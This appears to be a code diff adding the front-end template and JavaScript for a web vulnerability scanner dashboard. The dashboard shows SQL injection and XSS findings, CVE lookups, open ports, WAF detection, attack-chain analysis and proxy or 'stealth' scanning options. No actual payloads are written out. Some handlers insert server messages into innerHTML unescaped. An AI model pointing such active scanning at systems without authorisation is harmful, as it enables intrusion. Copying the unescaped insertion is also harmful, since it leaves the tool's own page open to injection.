+                        class="term-val {% if result.file_upload_data and result.file_upload_data.vulnerable %}text-danger{% else %}{% endif %}"
+                        style="font-size: 0.9em; display:block; padding-left: 10px;">
+                        {% if result.file_upload_data and result.file_upload_data.details %}
+                        {{ result.file_upload_data.details }}
+                        {% else %}
+                        Not Vulnerable
+                        {% endif %}
+                    </span>
+                </p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > NVD DATABASE LOOKUP <i class="fa-solid fa-database"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <p><span class="term-label">KNOWN_CVES::</span> <br>
+                    <span id="res_cves" class="term-val"
+                        style="font-size: 0.85em; display:block; padding-left: 10px; max-height: 150px; overflow-y: auto;">
+                        {% if result.cve_data and result.cve_data|length > 0 %}
+                        {% if result.cve_data is mapping %}
+                        {% for tech, cves in result.cve_data.items() %}
+                        <b style="color:var(--neon-purple);">{{ tech }}</b>:<br>
+                        {% if cves is iterable and cves is not string %}
+                        {% for cve in cves %}
+                        &nbsp;&nbsp;- <span
+                            class="{% if 'CVE-' in cve|string %}text-danger{% else %}text-muted{% endif %}">{{ cve
+                            }}</span><br>
+                        {% endfor %}
+                        {% else %}
+                        &nbsp;&nbsp;- <span class="text-muted">{{ cves }}</span><br>
+                        {% endif %}
+                        {% endfor %}
+                        {% else %}
+                        {% for cve in result.cve_data %}
+                        {% if cve is mapping %}
+                        <span class="text-danger" style="font-size:0.82em;">
+                            <b>{{ cve.get('id', 'CVE') }}</b>
+                            {% if cve.get('severity') %}<span style="color:#ff6b35;">[{{ cve.severity }}]</span>{% endif
+                            %}
+                            — {{ cve.get('description', '')[:80] }}
+                        </span><br>
+                        {% else %}
+                        <span class="text-danger">&nbsp;&nbsp;- {{ cve }}</span><br>
+                        {% endif %}
+                        {% endfor %}
+                        {% endif %}
+                        {% else %}
+                        <span style="color:var(--neon-green)">No CVEs Detected</span>
+                        {% endif %}
+                    </span>
+                </p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > ACTIVE VULNERABILITY SCAN <i class="fa-solid fa-bug"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+
+                <!-- Vulnerability Summary Table (dynamically rebuilt by JS on live scan) -->
+                <div id="res_vuln_table_wrap"
+                    style="margin-top: 15px; overflow-x: auto; {% if not result or not result.vulnerability_results %}display:none;{% endif %}">
+                    <table style="width: 100%; border-collapse: collapse; font-size: 0.85rem; color: #e2e8f0;">
+                        <thead style="background: rgba(59, 130, 246, 0.1);">
+                            <tr>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Vulnerability</th>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Parameter</th>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Classification</th>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Type / Context</th>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Payload</th>
+                                <th
+                                    style="padding: 10px; text-align: left; border-bottom: 1px solid rgba(59,130,246,0.3);">
+                                    Severity</th>
+                            </tr>
+                        </thead>
+                        <tbody id="res_vuln_tbody">
+                            {% if result and result.vulnerability_results %}
+                            {% for vuln in result.vulnerability_results %}
+                            <tr style="border-bottom: 1px solid rgba(255,255,255,0.05);">
+                                <td style="padding: 10px;">{{ vuln.vulnerability_type }}</td>
+                                <td style="padding: 10px; color: var(--neon-purple);">{{ vuln.parameter }}</td>
+                                <td style="padding: 10px; color: var(--neon-success); font-size: 0.8rem;">{{
+                                    vuln.description or 'No classification available' }}</td>
+                                <td style="padding: 10px; font-size:0.78rem; color:#94a3b8;">
+                                    {% if vuln.context %}{{ vuln.context }}
+                                    {% elif vuln.db_type %}DB: {{ vuln.db_type }}
+                                    {% elif vuln.payload_type %}{{ vuln.payload_type }}
+                                    {% else %}—{% endif %}
+                                </td>
+                                <td style="padding: 10px;"><code>{{ vuln.payload }}</code></td>
+                                <td style="padding: 10px;"><span
+                                        class="level risk-{{ vuln.severity.capitalize() if vuln.severity else 'Low' }}">{{
+                                        vuln.severity }}</span></td>
+                            </tr>
+                            {% endfor %}
+                            {% endif %}
+                        </tbody>
+                    </table>
+                </div>
+
+                <div id="res_vuln_cards" class="term-val"
+                    style="font-size: 0.85em; display:block; padding-left: 10px; margin-top: 15px;">
+                    {% if result and result.vulnerability_results %}
+                    {% for vuln in result.vulnerability_results %}
+                    <div class="vuln-box {% if vuln.severity == 'HIGH' %}high-risk{% else %}med-risk{% endif %}"
+                        style="margin-bottom: 15px; padding: 15px; border-left: 4px solid {% if vuln.severity == 'HIGH' %}#ef4444{% else %}#f59e0b{% endif %}; background: rgba(0,0,0,0.2);">
+                        <div
+                            style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 10px;">
+                            <b
+                                style="color: {% if vuln.severity == 'HIGH' %}#ef4444{% else %}#f59e0b{% endif %}; font-size: 1.1rem;">
+                                <i class="fa-solid fa-triangle-exclamation"></i> {{ vuln.vulnerability_type }}
+                            </b>
+                            <span class="level risk-{{ vuln.severity.capitalize() }}">{{ vuln.severity }}</span>
+                        </div>
+                        <div style="font-size: 0.9rem; color: #e2e8f0; line-height: 1.6;">
+                            <p style="margin: 5px 0;"><span class="term-label">TARGET_ENDPOINT:</span> <span
+                                    style="color: var(--neon-blue);">{{ vuln.target_url }}</span></p>
+                            <p style="margin: 5px 0;"><span class="term-label">VULNERABLE_PARAM:</span> <span
+                                    style="color: var(--neon-purple);">{{ vuln.parameter }}</span> ({{ vuln.method }})
+                            </p>
+                            <p style="margin: 5px 0;"><span class="term-label">INJECTED_PAYLOAD:</span> <code
+                                    style="background: rgba(255,255,255,0.1); padding: 2px 6px; border-radius: 4px; color: #60a5fa;">{{ vuln.payload }}</code>
+                            </p>
+                            <p style="margin: 5px 0;"><span class="term-label">PAYLOAD_DESCRIPTION:</span> <span
+                                    style="color:var(--neon-success);">{{ vuln.description or 'No description available'
+                                    }}</span></p>
+
+                            {% if vuln.error_message or vuln.evidence %}
+                            <div
+                                style="margin-top: 10px; padding: 10px; background: #000; border: 1px solid rgba(255,255,255,0.1); border-radius: 4px;">
+                                <span class="term-label"
+                                    style="display: block; margin-bottom: 5px; font-size: 0.75rem; text-transform: uppercase; color: #94a3b8;">Raw
+                                    Evidence / Response Fragment:</span>
+                                <code style="color: #4ade80; font-size: 0.85rem; word-break: break-all;">
+                                                    {{ vuln.error_message if vuln.error_message else vuln.evidence }}
+                                                </code>
+                            </div>
+                            {% endif %}
+                        </div>
+                    </div>
+                    {% endfor %}
+                    {% else %}
+                    <span style="color:var(--neon-green)">No SQLi or XSS Vulnerabilities Detected</span>
+                    {% endif %}
+                </div>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > AI VULNERABILITY INSIGHT <i class="fa-solid fa-sparkles"
+                        style="color: var(--neon-purple); margin-left: 5px;"></i>
+                </div>
+                <p id="res_ai_inline" style="color: #94a3b8; font-style: italic; line-height: 1.5; margin-top: 5px;">
+                    {% if ai_explanation %}
+                    {{ ai_explanation }}
+                    {% else %}
+                    AI Analysis unavailable for this scan.
+                    {% endif %}
+                </p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > EDUCATIONAL INSIGHT: SEVERITY LEVELS <i class="fa-solid fa-graduation-cap"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <div style="font-size: 0.85rem; color: #94a3b8; margin-top: 10px;">
+                    <ul style="list-style: none; padding-left: 0;">
+                        <li><b style="color: #ef4444;">HIGH:</b> SQL Injection confirmed via database errors or
+                            time-based delays.</li>
+                        <li><b style="color: #f59e0b;">MEDIUM:</b> Suspicious database behavior or reflected XSS
+                            detected.</li>
+                        <li><b style="color: #3b82f6;">LOW:</b> Information disclosure (e.g., server version leaks).
+                        </li>
+                    </ul>
+                </div>
+
+                <div class="scanning-bar"
+                    style="margin-top: 10px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:5px;">
+                    > Session ID: {{ range(10000, 99999) | random }}-{{ range(1000, 9999) | random }} <span
+                        class="blink">_</span>
+                </div>
+            </div>
+        </div> <!-- end terminal -->
+    </div> <!-- end resultsContent -->
+
+    <div id="idleTerminal" class="terminal"
+        style="{% if result %}display:none;{% endif %} align-items:center; justify-content:center; color:rgba(255,255,255,0.1); font-size:1.2rem; display:flex;">
+        [ SYSTEM IDLE - INPUT TARGET ]
+    </div>
+</div>
+
+<!-- Bottom Metrics Row -->
+<div class="metrics-row" style="grid-column: 1 / 3; grid-row: 3 / 4; z-index: 5;">
+    <!-- HTTPS Status -->
+    <div class="metric-card card-https">
+        <div class="metric-icon">
+            <i class="fa-solid fa-lock"></i>
+        </div>
+        <div class="metric-info">
+            <div class="metric-name">HTTPS Status</div>
+            <div class="metric-value">
+                <span id="metric_https">{% if result %}{{ result.https }}{% else %}--{% endif %}</span>
+            </div>
+            <div class="metric-sub">Connection Security Protocol</div>
+        </div>
+    </div>
+
+    <!-- Risk Level -->
+    <div class="metric-card card-risk">
+        <div class="metric-icon">
+            <i class="fa-solid fa-triangle-exclamation"></i>
+        </div>
+        <div class="metric-info">
+            <div class="metric-name">Risk Level</div>
+            <div id="metric_risk" class="metric-value risk-{{ result.risk.capitalize() if result else '' }}">
+                {% if result %}{{ result.risk }}{% else %}--{% endif %}
+            </div>
+            <div class="metric-sub">Calculated Threat Index</div>
+        </div>
+    </div>
+
+    <!-- Public IP -->
+    <div class="metric-card card-ip">
+        <div class="metric-icon">
+            <i class="fa-solid fa-globe"></i>
+        </div>
+        <div class="metric-info">
+            <div class="metric-name">Public IP Address</div>
+            <div class="metric-value">
+                <span id="metric_ip">{% if result %}{{ result.ip }}{% else %}--{% endif %}</span>
+            </div>
+            <div class="metric-sub">Resolved Host Origin</div>
+        </div>
+    </div>
+
+    <!-- Open Ports -->
+    <div class="metric-card card-ports">
+        <div class="metric-icon">
+            <i class="fa-solid fa-server"></i>
+        </div>
+        <div class="metric-info">
+            <div class="metric-name">Open Ports</div>
+            <div id="metric_ports" class="metric-value" style="font-size: 0.95rem;">
+                {% if result %}
+                {% if result.ports %}
+                {{ result.ports | map('replace', ' (', '(') | join(', ') }}
+                {% else %}
+                None / Timeout
+                {% endif %}
+                {% else %}
+                --
+                {% endif %}
+            </div>
+            <div class="metric-sub">Exposed Services Scanned</div>
+        </div>
+    </div>
+</div>
+
+<!-- AI Security Analysis Panel -->
+<div id="aiAnalysisPanel" class="panel"
+    style="grid-column: 1 / -1; margin-top: 1.5rem; z-index: 10; {% if not result %}display:none;{% endif %}">
+    <button class="btn-print" onclick="window.print()"><i class="fa-solid fa-print"></i> Print Report</button>
+    <h2 class="panel-title" style="color: var(--neon-purple);"><i class="fa-solid fa-brain"></i> AI Security Analysis
+    </h2>
+    <div id="res_ai_panel" class="terminal"
+        style="font-size: 0.95rem; line-height: 1.6; color: #e2e8f0; border-color: rgba(139, 92, 246, 0.3);">
+        {% if ai_explanation %}{{ ai_explanation }}{% else %}AI Analysis unavailable for this scan.{% endif %}
+    </div>
+</div>
+
+<!-- Attack Chain Panel -->
+<div class="panel" id="attackChainPanel"
+    style="grid-column: 1 / -1; margin-top: 1.2rem; border-color: rgba(255,45,85,0.2); z-index: 10; {% if not result or not result.scan_id %}display:none;{% endif %}">
+    <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:18px;">
+        <h2 class="panel-title" style="color:#ff2d55; margin:0;">
+            <i class="fa-solid fa-link"></i> Automated Attack Chain Analysis
+        </h2>
+        <div style="display:flex; gap:10px; align-items:center;">
+            <div id="chainSummaryBadge" style="font-family:var(--font-mono); font-size:0.75rem; color:#64748b;"></div>
+            <a id="chain_topology_link"
+                href="{% if result and result.scan_id %}/topology/{{ result.scan_id }}{% else %}#{% endif %}"
+                style="background:rgba(0,212,255,0.08); border:1px solid rgba(0,212,255,0.25); color:var(--neon-blue); padding:6px 14px; border-radius:4px; text-decoration:none; font-size:0.78rem; font-family:var(--font-mono);">
+                <i class="fa-solid fa-circle-nodes"></i> TOPOLOGY
+            </a>
+            <a id="chain_pdf_link"
+                href="{% if result and result.scan_id %}/generate_report/{{ result.scan_id }}{% else %}#{% endif %}"
+                style="background:rgba(121,40,202,0.08); border:1px solid rgba(121,40,202,0.3); color:#a855f7; padding:6px 14px; border-radius:4px; text-decoration:none; font-size:0.78rem; font-family:var(--font-mono);">
+                <i class="fa-solid fa-file-pdf"></i> REPORT
+            </a>
+        </div>
+    </div>
+    <div id="chainLoadingState"
+        style="display:none; padding:40px; text-align:center; color:var(--neon-blue); font-family:var(--font-mono); font-size:0.82rem; background:rgba(0,0,0,0.2); border-radius:8px;">
+        <i class="fa-solid fa-spinner fa-spin"></i> &nbsp;Finalizing chain analysis...
+    </div>
+    <div id="chainResults" style="display:none;">
+        <div id="chainsGrid"
+            style="display:grid; grid-template-columns: repeat(auto-fill, minmax(400px, 1fr)); gap:20px;">
+            <!-- Result cards go here -->
+        </div>
+    </div>
+</div>
+</div>
+
+<!-- ══ PHASE 2: MONITOR ADD MODAL ══ -->
+<div id="monitorModal"
+    style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.75); z-index:9999; align-items:center; justify-content:center; backdrop-filter:blur(4px);">
+    <div
+        style="background:#0f1629; border:1px solid rgba(48,209,88,0.3); border-radius:10px; padding:30px; width:460px; max-width:95vw; box-shadow:0 0 40px rgba(48,209,88,0.15);">
+        <h3 style="color:#30d158; margin:0 0 6px; font-size:1.1rem;"><i class="fa-solid fa-satellite-dish"></i> Add to
+            Monitor Watchlist</h3>
+        <p style="color:#64748b; font-size:0.82rem; margin:0 0 20px;">Configure continuous monitoring and
+            change-detection alerts.</p>
+
+        <div style="margin-bottom:14px;">
+            <label
+                style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">TARGET
+                URL</label>
+            <input id="monitorUrl" type="text"
+                style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.85rem;"
+                readonly>
+        </div>
+
+        <div style="display:grid; grid-template-columns:1fr 1fr; gap:12px; margin-bottom:14px;">
+            <div>
+                <label
+                    style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">SCAN
+                    INTERVAL</label>
+                <select id="monitorInterval"
+                    style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.85rem;">
+                    <option value="6">Every 6 hours</option>
+                    <option value="12">Every 12 hours</option>
+                    <option value="24" selected>Every 24 hours</option>
+                    <option value="48">Every 48 hours</option>
+                </select>
+            </div>
+            <div>
+                <label
+                    style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">ALERT
+                    CHANNEL</label>
+                <select id="monitorWebhookType"
+                    style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.85rem;"
+                    onchange="toggleWebhookFields()">
+                    <option value="discord">Discord Webhook</option>
+                    <option value="telegram">Telegram Bot</option>
+                </select>
+            </div>
+        </div>
+
+        <div id="discordFields">
+            <label
+                style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">DISCORD
+                WEBHOOK URL</label>
+            <input id="monitorWebhookUrl" type="text" placeholder="https://discord.com/api/webhooks/..."
+                style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.82rem; margin-bottom:14px;">
+        </div>
+
+        <div id="telegramFields" style="display:none;">
+            <div style="display:grid; grid-template-columns:1fr 1fr; gap:12px; margin-bottom:14px;">
+                <div>
+                    <label
+                        style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">BOT
+                        TOKEN</label>
+                    <input id="monitorBotToken" type="text" placeholder="123456:ABC..."
+                        style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.82rem;">
+                </div>
+                <div>
+                    <label
+                        style="font-size:0.78rem; color:#94a3b8; display:block; margin-bottom:5px; letter-spacing:1px; font-family:var(--font-mono);">CHAT
+                        ID</label>
+                    <input id="monitorChatId" type="text" placeholder="-100123456789"
+                        style="width:100%; background:rgba(0,0,0,0.4); border:1px solid rgba(255,255,255,0.1); color:#e2e8f0; padding:9px 12px; border-radius:4px; font-family:var(--font-mono); font-size:0.82rem;">
+                </div>
+            </div>
+        </div>
+
+        <div id="monitorModalMsg" style="font-size:0.8rem; min-height:20px; margin-bottom:12px; color:#64748b;"></div>
+
+        <div style="display:flex; gap:10px;">
+            <button onclick="submitMonitor()"
+                style="flex:1; background:rgba(48,209,88,0.12); border:1px solid rgba(48,209,88,0.3); color:#30d158; padding:10px; border-radius:5px; font-family:var(--font-mono); font-size:0.85rem; cursor:pointer; letter-spacing:1px;">
+                <i class="fa-solid fa-plus"></i> ADD TARGET
+            </button>
+            <button onclick="testWebhook()"
+                style="background:rgba(0,212,255,0.08); border:1px solid rgba(0,212,255,0.2); color:var(--neon-blue); padding:10px 16px; border-radius:5px; font-family:var(--font-mono); font-size:0.85rem; cursor:pointer;">
+                TEST
+            </button>
+            <button onclick="closeMonitorModal()"
+                style="background:rgba(255,255,255,0.04); border:1px solid rgba(255,255,255,0.1); color:#64748b; padding:10px 16px; border-radius:5px; font-family:var(--font-mono); font-size:0.85rem; cursor:pointer;">
+                CANCEL
+            </button>
+        </div>
+    </div>
+</div>
+{% endblock %}
+
+{% block extra_scripts %}
+<!-- Real-time Scan Controller (SSE) -->
+<script>
+    var network = null;
+    var nodes = new vis.DataSet([]);
+    var edges = new vis.DataSet([]);
+    var riskChart = null;
+
+    function initThreatMap(targetUrl) {
+        const container = document.getElementById('threatMap');
+        if (!container) return;
+        container.innerHTML = '';
+
+        // Show legend
+        const legend = document.getElementById('threatMapLegend');
+        if (legend) legend.style.display = 'flex';
+
+        nodes = new vis.DataSet([
+            { id: 1, label: targetUrl.replace('https://', '').replace('http://', '').split('/')[0], shape: 'dot', color: { background: '#3b82f6', border: '#60a5fa', highlight: { background: '#60a5fa', border: '#fff' } }, size: 22, font: { color: '#fff', size: 11, face: 'Courier New' }, borderWidth: 2, shadow: { enabled: true, color: 'rgba(59,130,246,0.6)', size: 12 } }
+        ]);
+        edges = new vis.DataSet([]);
+
+        const data = { nodes: nodes, edges: edges };
+        const options = {
+            nodes: { font: { color: '#c4c9d4', size: 10, face: 'Courier New' }, borderWidth: 2, shadow: { enabled: true, size: 8 } },
+            edges: { color: { color: 'rgba(59,130,246,0.35)', highlight: '#3b82f6', hover: '#60a5fa' }, width: 1.5, smooth: { type: 'curvedCW', roundness: 0.2 }, arrows: { to: { enabled: true, scaleFactor: 0.5 } } },
+            physics: { enabled: true, stabilization: { iterations: 100 }, barnesHut: { gravitationalConstant: -3000, centralGravity: 0.3, springLength: 120 } },
+            interaction: { hover: true, tooltipDelay: 200, zoomView: true, dragView: true },
+            layout: { improvedLayout: true }
+        };
+        network = new vis.Network(container, data, options);
+    }
+
+    window.populateMapFromResult = function (targetUrl, result) {
+        if (!result) return;
+        initThreatMap(targetUrl);
+
+        // Add nodes based on result data
+        if (result.ip && result.ip !== 'Unknown') {
+            if (!nodes.get(2)) { nodes.add({ id: 2, label: 'Host: ' + result.ip, shape: 'dot', color: '#8b5cf6', size: 15 }); edges.add({ from: 1, to: 2 }); }
+        }
+        if (result.ports && result.ports.length > 0) {
+            if (!nodes.get(3)) { nodes.add({ id: 3, label: 'Services (' + result.ports.length + ')', shape: 'dot', color: '#10b981', size: 15 }); edges.add({ from: 1, to: 3 }); }
+        }
+        if (result.subdomains && result.subdomains.length > 0 && result.subdomains[0] !== 'No subdomains found') {
+            if (!nodes.get(4)) { nodes.add({ id: 4, label: 'Subdomains', shape: 'dot', color: '#3b82f6', size: 15 }); edges.add({ from: 1, to: 4 }); }
+        }
+        if (result.vulnerability_results && result.vulnerability_results.length > 0) {
+            if (!nodes.get(5)) { nodes.add({ id: 5, label: 'Vulnerabilities', shape: 'star', color: '#ef4444', size: 20 }); edges.add({ from: 1, to: 5 }); }
+            result.vulnerability_results.forEach((v, idx) => {
+                const vId = 100 + idx;
+                nodes.add({ id: vId, label: v.vulnerability_type || 'Vuln', shape: 'star', color: { background: '#ef4444', border: '#fca5a5' }, size: 12, font: { color: '#fff', size: 9 } });
+                edges.add({ from: 5, to: vId });
+            });
+        }
+        if (result.technology && result.technology !== 'Unknown') {
+            if (!nodes.get(6)) { nodes.add({ id: 6, label: 'Tech Stack', shape: 'triangle', color: '#f59e0b', size: 15 }); edges.add({ from: 1, to: 6 }); }
+        }
+        if (result.waf && result.waf !== 'None Detected' && result.waf !== 'Unknown') {
+            if (!nodes.get(7)) { nodes.add({ id: 7, label: 'Shield: ' + result.waf, shape: 'diamond', color: '#06b6d4', size: 15 }); edges.add({ from: 1, to: 7 }); }
+        }
+    };
+
+    // Stop active scan
+    window.stopActiveScan = function () {
+        if (window._activeEventSource) {
+            window._activeEventSource.close();
+            window._activeEventSource = null;
+        }
+        const stopBtn = document.getElementById('stopScanBtn');
+        const mainBtn = document.getElementById('mainScanBtn');
+        if (stopBtn) stopBtn.style.display = 'none';
+        if (mainBtn) mainBtn.style.display = 'block';
+        const logsContainer = document.getElementById('liveLogs');
+        if (logsContainer) {
+            logsContainer.innerHTML += '<div style="color:var(--neon-danger); font-family:var(--font-mono); padding:6px 0;">[ SCAN CANCELLED BY USER ]</div>';
+        }
+    };
+
+    // Global Scan Function
+    window.runScan = function (useEmergency = false) {
+        const target = document.getElementById('targetUrl').value;
+        let proxy = document.getElementById('proxyUrl').value;
+        if (!target) return;
+
+        // Sanitize proxy input
+        if (!proxy || proxy === 'undefined' || proxy === 'null') {
+            proxy = '';
+        }
+
+        // Reset UI
+        const scanForm = document.getElementById('scanForm');
+        if (scanForm) {
+            scanForm.style.opacity = '0.5';
+            scanForm.style.pointerEvents = 'none';
+        }
+
+        // Toggle Progress View
+        const statsGrid = document.getElementById('statsGrid');
+        if (statsGrid) statsGrid.style.display = 'none';
+
+        const liveOverlay = document.getElementById('liveAnimationOverlay');
+        if (liveOverlay) liveOverlay.style.display = 'block';
+
+        const awaitingScore = document.getElementById('awaitingScore');
+        if (awaitingScore) awaitingScore.style.display = 'none';
+
+        const idleTerminal = document.getElementById('idleTerminal');
+        if (idleTerminal) idleTerminal.style.display = 'none';
+
+        const chartContainer = document.getElementById('chartContainer');
+        if (chartContainer) chartContainer.style.display = 'block';
+
+        const logsContainer = document.getElementById('liveLogs');
+        if (logsContainer && !useEmergency) logsContainer.innerHTML = '';
+
+        // NEW: Show results panel immediately with placeholders
+        if (typeof setScanningState === 'function') {
+            setScanningState(target);
+        }
+
+        initThreatMap(target);
+
+        const emergencyParam = useEmergency ? '&emergency=true' : '';
+        const isStealth = localStorage.getItem('cs_stealth_mode') === 'true';
+        const stealthParam = isStealth ? '&stealth_mode=true' : '';
+        const scanMode = document.getElementById('scanMode').value;
+        const eventSource = new EventSource(`/api/scan_stream?url=${encodeURIComponent(target)}&proxy=${encodeURIComponent(proxy)}&scan_mode=${scanMode}${emergencyParam}${stealthParam}`);
+        window._activeEventSource = eventSource;
+        const stopBtn = document.getElementById('stopScanBtn');
+        const mainBtn = document.getElementById('mainScanBtn');
+        if (stopBtn) stopBtn.style.display = 'block';
+        if (mainBtn) mainBtn.style.display = 'none';
+
+        let errorTimeout = null;
+
+        eventSource.onmessage = function (e) {
+            // Clear any pending error display if we get a message
+            if (errorTimeout) {
+                clearTimeout(errorTimeout);
+                errorTimeout = null;
+            }
+
+            // Handle heatbeat comments
+            if (e.data === ':heartbeat') return;
+
+            const data = JSON.parse(e.data);
+
+            if (data.status === 'proxy_failure') {
+                eventSource.close();
+                if (logsContainer) {
+                    const line = document.createElement('div');
+                    line.style.background = 'rgba(239, 68, 68, 0.2)';
+                    line.style.padding = '15px';
+                    line.style.border = '1px solid var(--neon-danger)';
+                    line.style.borderRadius = '8px';
+                    line.style.marginTop = '10px';
+                    line.innerHTML = `
+                            <strong style="color: var(--neon-danger)">🛡️ PROXY PROTECTION HALT</strong><br>
+                            <p style="margin: 5px 0; font-size: 0.9rem;">${data.message}</p>
+                            <small style="color: var(--text-muted)">Reason: ${data.error}</small><br><br>
+                            <div style="display: flex; gap: 10px;">
+                                <button onclick="window.runScan(false)" class="btn-scan" style="padding: 5px 15px; font-size: 0.8rem; width: auto; background: var(--neon-blue)">Retry Tunnel</button>
+                                <button onclick="window.runScan(true)" class="btn-scan" style="padding: 5px 15px; font-size: 0.8rem; width: auto; background: var(--neon-danger)">Emergency Bypass (Leak Risk)</button>
+                            </div>
+                        `;
+                    logsContainer.appendChild(line);
+                    logsContainer.scrollTop = logsContainer.scrollHeight;
+                }
+                return;
+            }
+
+            if (data.status === 'initializing' || data.status === 'progress' || data.status === 'info') {
+                if (logsContainer) {
+                    const line = document.createElement('div');
+                    const color = data.status === 'info' ? 'var(--neon-purple)' : 'var(--neon-blue)';
+                    const badge = document.createElement('span');
+                    badge.style.color = color;
+                    badge.textContent = `[${data.status.toUpperCase()}] `;
+                    const msg = document.createTextNode(data.message);
+                    line.appendChild(badge);
+                    line.appendChild(msg);
+                    logsContainer.appendChild(line);
+                    logsContainer.scrollTop = logsContainer.scrollHeight;
+                }
+
+                // Dynamic Node Addition (Synced with app.py label_map)
+                const msg = data.message.toLowerCase();
+                if (msg.indexOf("target ip") !== -1 || msg.indexOf("ip address") !== -1) {
+                    if (nodes && !nodes.get(2)) { nodes.add({ id: 2, label: 'Host IP', shape: 'dot', color: '#8b5cf6', size: 15 }); edges.add({ from: 1, to: 2 }); }
+                }
+                if (msg.indexOf("open ports") !== -1 || msg.indexOf("services") !== -1 || msg.indexOf("port scan") !== -1) {
+                    if (nodes && !nodes.get(3)) { nodes.add({ id: 3, label: 'Services', shape: 'dot', color: '#10b981', size: 15 }); edges.add({ from: 1, to: 3 }); }
+                }
+                if (msg.indexOf("subdomain") !== -1) {
+                    if (nodes && !nodes.get(4)) { nodes.add({ id: 4, label: 'Subdomains', shape: 'dot', color: '#3b82f6', size: 15 }); edges.add({ from: 1, to: 4 }); }
+                }
+                if (msg.indexOf("vulnerability") !== -1 || msg.indexOf("vuln") !== -1 || msg.indexOf("analysis") !== -1) {
+                    if (nodes && !nodes.get(5)) { nodes.add({ id: 5, label: 'Vulnerabilities', shape: 'star', color: '#ef4444', size: 20 }); edges.add({ from: 1, to: 5 }); }
+                }
+                if (msg.indexOf("cms") !== -1 || msg.indexOf("tech stack") !== -1 || msg.indexOf("technology") !== -1) {
+                    if (nodes && !nodes.get(6)) { nodes.add({ id: 6, label: 'Tech Stack', shape: 'triangle', color: '#f59e0b', size: 15 }); edges.add({ from: 1, to: 6 }); }
+                }
+                if (msg.indexOf("waf") !== -1 || msg.indexOf("firewall") !== -1 || msg.indexOf("shield") !== -1) {
+                    if (nodes && !nodes.get(7)) { nodes.add({ id: 7, label: 'Shield / WAF', shape: 'diamond', color: '#06b6d4', size: 15 }); edges.add({ from: 1, to: 7 }); }
+                }
+            }
+
+            if (data.status === 'error') {
+                eventSource.close();
+                window._activeEventSource = null;
+                const stopBtnEl = document.getElementById('stopScanBtn');
+                const mainBtnEl = document.getElementById('mainScanBtn');
+                if (stopBtnEl) stopBtnEl.style.display = 'none';
+                if (mainBtnEl) mainBtnEl.style.display = 'block';
+                const scanFormEl = document.getElementById('scanForm');
+                if (scanFormEl) { scanFormEl.style.opacity = '1'; scanFormEl.style.pointerEvents = 'auto'; }
+                if (logsContainer) {
+                    const errLine = document.createElement('div');
+                    errLine.style.cssText = 'color:var(--neon-danger);background:rgba(239,68,68,0.1);padding:10px;border-radius:6px;margin-top:8px;border:1px solid rgba(239,68,68,0.3);';
+                    errLine.innerHTML = `<i class="fa-solid fa-triangle-exclamation"></i> <strong>ERROR:</strong> ${data.message || 'Scan failed. Please try again.'}`;
+                    logsContainer.appendChild(errLine);
+                    logsContainer.scrollTop = logsContainer.scrollHeight;
+                }
+                return;
+            }
+
+            if (data.status === 'completed') {
+                eventSource.close();
+                window._activeEventSource = null;
+                const stopBtnEl = document.getElementById('stopScanBtn');
+                const mainBtnEl = document.getElementById('mainScanBtn');
+                if (stopBtnEl) stopBtnEl.style.display = 'none';
+                if (mainBtnEl) mainBtnEl.style.display = 'block';
+                if (logsContainer) {
+                    const line = document.createElement('div');
+                    const doneBadge = document.createElement('span');
+                    doneBadge.style.color = 'var(--neon-success)';
+                    doneBadge.textContent = '[DONE] ';
+                    const doneMsg = document.createTextNode(data.message);
+                    line.appendChild(doneBadge);
+                    line.appendChild(doneMsg);
+                    logsContainer.appendChild(line);
